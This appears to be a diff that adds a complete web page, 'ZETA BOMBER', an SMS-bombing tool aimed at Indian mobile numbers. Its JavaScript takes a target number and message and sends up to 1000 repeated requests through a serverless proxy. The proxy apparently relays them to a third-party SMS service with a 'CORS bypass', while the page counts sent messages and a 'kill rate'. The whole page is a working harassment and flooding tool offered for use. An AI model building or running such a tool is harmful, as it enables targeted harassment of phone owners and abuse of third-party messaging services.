@@ -1,0 +1,540 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🔥 ZETA BOMBER — VERCEL EDITION — INDIA +91</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', monospace;
+        }
+        
+        body {
+            background: #0a0a0a;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 15px;
+            background-image: radial-gradient(#00ff41 1px, transparent 1px);
+            background-size: 40px 40px;
+        }
+        
+        .terminal {
+            background: #111111;
+            border: 3px solid #00ff41;
+            border-radius: 20px;
+            width: 100%;
+            max-width: 550px;
+            overflow: hidden;
+            box-shadow: 0 0 50px rgba(0, 255, 65, 0.4);
+        }
+        
+        .header {
+            background: #1a1a1a;
+            padding: 20px;
+            border-bottom: 3px solid #00ff41;
+            text-align: center;
+        }
+        
+        .glitch {
+            color: #00ff41;
+            font-size: 1.9em;
+            font-weight: bold;
+            text-shadow: 3px 3px 0 #ff00ff, -3px -3px 0 #00ffff;
+            letter-spacing: 4px;
+        }
+        
+        .subhead {
+            color: #00ff41;
+            opacity: 0.7;
+            font-size: 0.85em;
+            margin-top: 5px;
+        }
+        
+        .badge-container {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 15px;
+            flex-wrap: wrap;
+        }
+        
+        .badge {
+            background: #00ff41;
+            color: #000;
+            padding: 5px 15px;
+            border-radius: 25px;
+            font-size: 0.75em;
+            font-weight: bold;
+            text-transform: uppercase;
+        }
+        
+        .badge.red {
+            background: #ff4444;
+            color: #fff;
+        }
+        
+        .badge.blue {
+            background: #4444ff;
+            color: #fff;
+        }
+        
+        .content {
+            padding: 25px;
+        }
+        
+        .field {
+            margin-bottom: 22px;
+        }
+        
+        .field label {
+            display: block;
+            color: #00ff41;
+            margin-bottom: 8px;
+            font-weight: bold;
+            font-size: 0.95em;
+        }
+        
+        .phone-group {
+            display: flex;
+            background: #0a0a0a;
+            border: 2px solid #00ff41;
+            border-radius: 10px;
+            overflow: hidden;
+        }
+        
+        .country-code {
+            background: #1a1a1a;
+            color: #00ff41;
+            padding: 14px 18px;
+            font-weight: bold;
+            border-right: 2px solid #00ff41;
+            font-size: 1.1em;
+        }
+        
+        .phone-group input {
+            flex: 1;
+            background: #0a0a0a;
+            border: none;
+            color: #00ff41;
+            padding: 14px 18px;
+            font-size: 1.1em;
+            outline: none;
+        }
+        
+        input {
+            width: 100%;
+            background: #0a0a0a;
+            border: 2px solid #00ff41;
+            color: #00ff41;
+            padding: 14px 18px;
+            font-size: 1em;
+            border-radius: 10px;
+            outline: none;
+        }
+        
+        .row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+            margin-bottom: 22px;
+        }
+        
+        .method-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 12px;
+            margin-bottom: 22px;
+        }
+        
+        .method-btn {
+            background: #0a0a0a;
+            border: 2px solid #00ff41;
+            color: #00ff41;
+            padding: 14px 10px;
+            font-size: 0.95em;
+            cursor: pointer;
+            border-radius: 8px;
+            text-align: center;
+            font-weight: bold;
+        }
+        
+        .method-btn.active {
+            background: #00ff41;
+            color: #0a0a0a;
+        }
+        
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 12px;
+            margin: 25px 0 20px;
+        }
+        
+        .stat-box {
+            background: #0a0a0a;
+            border: 2px solid #00ff41;
+            border-radius: 10px;
+            padding: 15px 10px;
+            text-align: center;
+        }
+        
+        .stat-value {
+            color: #00ff41;
+            font-size: 2.4em;
+            font-weight: bold;
+        }
+        
+        .stat-label {
+            color: #00ff41;
+            font-size: 0.7em;
+            opacity: 0.7;
+            text-transform: uppercase;
+        }
+        
+        .actions {
+            display: grid;
+            grid-template-columns: 2fr 1fr;
+            gap: 12px;
+            margin: 20px 0;
+        }
+        
+        button {
+            padding: 16px;
+            font-size: 1.2em;
+            font-weight: bold;
+            border: none;
+            border-radius: 10px;
+            cursor: pointer;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+        
+        .btn-start {
+            background: #00ff41;
+            color: #000;
+        }
+        
+        .btn-stop {
+            background: #ff4444;
+            color: #000;
+        }
+        
+        .btn-reset {
+            background: #333;
+            color: #00ff41;
+            border: 2px solid #00ff41;
+            width: 100%;
+            margin-top: 10px;
+        }
+        
+        .proxy-status {
+            background: #0a0a0a;
+            border: 2px solid #4444ff;
+            border-radius: 8px;
+            padding: 12px;
+            margin: 15px 0;
+            color: #4444ff;
+            text-align: center;
+            font-weight: bold;
+        }
+        
+        .console {
+            background: #0a0a0a;
+            border: 2px solid #00ff41;
+            border-radius: 10px;
+            padding: 18px;
+            height: 220px;
+            overflow-y: auto;
+            font-size: 0.9em;
+            margin: 20px 0 15px;
+        }
+        
+        .console-line {
+            color: #00ff41;
+            margin: 5px 0;
+            padding-bottom: 4px;
+            border-bottom: 1px solid rgba(0, 255, 65, 0.1);
+        }
+        
+        .console-line::before {
+            content: "🔥";
+            margin-right: 8px;
+            opacity: 0.7;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: #1a1a1a;
+            margin: 15px 0;
+            border-radius: 3px;
+            overflow: hidden;
+            border: 1px solid #00ff41;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: #00ff41;
+            width: 0%;
+            transition: width 0.3s;
+        }
+        
+        .footer {
+            background: #1a1a1a;
+            padding: 18px;
+            text-align: center;
+            color: #00ff41;
+            font-size: 0.75em;
+            border-top: 3px solid #00ff41;
+        }
+    </style>
+</head>
+<body>
+    <div class="terminal">
+        <div class="header">
+            <div class="glitch">ZETA BOMBER</div>
+            <div class="subhead">VERCEL EDITION — PROXY MODE</div>
+            <div class="badge-container">
+                <span class="badge">🔥 ALPHA API</span>
+                <span class="badge red">🇮🇳 +91 LOCKED</span>
+                <span class="badge blue">⚡ VERCEL</span>
+            </div>
+        </div>
+        
+        <div class="content">
+            <div class="field">
+                <label>🎯 TARGET NUMBER (INDIA)</label>
+                <div class="phone-group">
+                    <span class="country-code">+91</span>
+                    <input type="tel" id="phone" placeholder="9876543210" maxlength="10" inputmode="numeric" value="9876543210">
+                </div>
+                <small style="color:#00ff41; opacity:0.6; display:block; margin-top:6px;">➜ 10-digit Indian mobile number</small>
+            </div>
+            
+            <div class="field">
+                <label>💬 MESSAGE PAYLOAD</label>
+                <input type="text" id="message" value="🔥 ZETA VERCEL BOMB! +91 TARGET LOCKED 🔥" placeholder="SMS text">
+            </div>
+            
+            <div class="row">
+                <div class="field">
+                    <label>⏱️ DELAY (MS)</label>
+                    <input type="number" id="delay" value="200" min="50" max="5000" step="10">
+                </div>
+                <div class="field">
+                    <label>🔄 BOMB COUNT</label>
+                    <input type="number" id="count" value="75" min="1" max="1000">
+                </div>
+            </div>
+            
+            <div class="proxy-status">
+                ⚡ ACTIVE PROXY: /api/proxy — VERCEL SERVERLESS
+            </div>
+            
+            <div class="progress-bar">
+                <div class="progress-fill" id="progress"></div>
+            </div>
+            
+            <div class="stats">
+                <div class="stat-box">
+                    <div class="stat-value" id="sentCount">0</div>
+                    <div class="stat-label">SENT</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="failedCount">0</div>
+                    <div class="stat-label">FAILED</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="successRate">0%</div>
+                    <div class="stat-label">KILL RATE</div>
+                </div>
+            </div>
+            
+            <div class="actions">
+                <button class="btn-start" id="startBtn">🔥 INITIATE</button>
+                <button class="btn-stop" id="stopBtn">⛔ TERMINATE</button>
+            </div>
+            <button class="btn-reset" id="resetBtn">🧹 CLEAR CONSOLE</button>
+            
+            <div class="console" id="console">
+                <div class="console-line">[ZETA] Vercel Core initialized</div>
+                <div class="console-line">[PROXY] API endpoint: /api/proxy</div>
+                <div class="console-line">[ALPHA] Your API: greatonlinetools.com</div>
+                <div class="console-line">[INDIA] +91 format locked</div>
+                <div class="console-line">[READY] Waiting for target</div>
+            </div>
+        </div>
+        
+        <div class="footer">
+            ⚡ VERCEL DEPLOYMENT — CORS BYPASS ACTIVE — FOR ALPHA ⚡
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            const state = {
+                active: false,
+                sent: 0,
+                failed: 0,
+                controllers: []
+            };
+            
+            const el = {
+                phone: document.getElementById('phone'),
+                message: document.getElementById('message'),
+                delay: document.getElementById('delay'),
+                count: document.getElementById('count'),
+                sentCount: document.getElementById('sentCount'),
+                failedCount: document.getElementById('failedCount'),
+                successRate: document.getElementById('successRate'),
+                console: document.getElementById('console'),
+                startBtn: document.getElementById('startBtn'),
+                stopBtn: document.getElementById('stopBtn'),
+                resetBtn: document.getElementById('resetBtn'),
+                progress: document.getElementById('progress')
+            };
+            
+            function log(msg, type = 'info') {
+                const line = document.createElement('div');
+                line.className = 'console-line';
+                const time = new Date().toLocaleTimeString('en-IN', { hour12: false });
+                line.textContent = `[${time}] ${msg}`;
+                el.console.appendChild(line);
+                el.console.scrollTop = el.console.scrollHeight;
+            }
+            
+            function validatePhone() {
+                let num = el.phone.value.replace(/\D/g, '');
+                if (num.startsWith('91') && num.length === 12) num = num.substring(2);
+                else if (num.startsWith('0') && num.length === 11) num = num.substring(1);
+                
+                if (num.length !== 10) {
+                    log(`❌ Need 10 digits, got ${num.length}`, 'error');
+                    return null;
+                }
+                if (!/^[6-9]/.test(num)) {
+                    log(`❌ Indian numbers start with 6-9`, 'error');
+                    return null;
+                }
+                return '+91' + num;
+            }
+            
+            function updateStats() {
+                el.sentCount.textContent = state.sent;
+                el.failedCount.textContent = state.failed;
+                const total = state.sent + state.failed;
+                const rate = total > 0 ? Math.round((state.sent / total) * 100) : 0;
+                el.successRate.textContent = rate + '%';
+                
+                const target = parseInt(el.count.value);
+                if (target > 0) {
+                    const progress = (state.sent + state.failed) / target * 100;
+                    el.progress.style.width = Math.min(progress, 100) + '%';
+                }
+            }
+            
+            async function bombWithProxy(phone, message) {
+                try {
+                    const controller = new AbortController();
+                    state.controllers.push(controller);
+                    
+                    // Vercel API endpoint (different from Netlify)
+                    const response = await fetch('/api/proxy', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ phone, message }),
+                        signal: controller.signal
+                    });
+                    
+                    const result = await response.json();
+                    
+                    if (response.ok) {
+                        state.sent++;
+                        log(`✅ Sent via Vercel proxy`, 'success');
+                        return true;
+                    } else {
+                        throw new Error(result.error || 'Proxy failed');
+                    }
+                } catch (err) {
+                    if (err.name !== 'AbortError') {
+                        state.failed++;
+                        log(`❌ Failed: ${err.message.substring(0, 30)}`, 'error');
+                    }
+                    return false;
+                }
+            }
+            
+            async function startBombing() {
+                const phone = validatePhone();
+                if (!phone) return;
+                
+                const message = el.message.value.trim() || 'ZETA BOMB!';
+                const repeat = parseInt(el.count.value);
+                const delay = parseInt(el.delay.value);
+                
+                log(`\n🔥🔥🔥 BOMBING INITIATED 🔥🔥🔥`);
+                log(`📍 Target: ${phone}`);
+                log(`🎯 Count: ${repeat} shots`);
+                
+                state.active = true;
+                state.sent = 0;
+                state.failed = 0;
+                updateStats();
+                
+                for (let i = 0; i < repeat && state.active; i++) {
+                    await bombWithProxy(phone, message);
+                    updateStats();
+                    
+                    if ((i + 1) % 15 === 0) {
+                        log(`📊 Progress: ${i + 1}/${repeat} shots`);
+                    }
+                    
+                    if (i < repeat - 1 && state.active) {
+                        await new Promise(r => setTimeout(r, delay));
+                    }
+                }
+                
+                if (state.active) {
+                    log(`\n✅ COMPLETE — Sent: ${state.sent}, Failed: ${state.failed}`);
+                }
+                
+                state.active = false;
+            }
+            
+            el.startBtn.addEventListener('click', () => {
+                if (state.active) {
+                    log('⚠️ Already bombing');
+                    return;
+                }
+                startBombing();
+            });
+            
+            el.stopBtn.addEventListener('click', () => {
+                log('⛔ TERMINATING...');
+                state.active = false;
+                state.controllers.forEach(c => c.abort());
+                state.controllers = [];
+                log('🛑 All threads killed');
+            });
+            
+            el.resetBtn.addEventListener('click', () => {
+                el.console.innerHTML = '<div class="console-line">[ZETA] Console cleared</div>';
+                log('Ready for next target');
+            });
+            
+            el.phone.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/\D/g, '').slice(0, 10);
+            });
+            
+            log('⚡ Vercel proxy: /api/proxy');
+            log('🔌 Alpha API: greatonlinetools.com via proxy');
+            log('🇮🇳 +91 India format locked');
+        })();
+    </script>
+</body>
+</html>
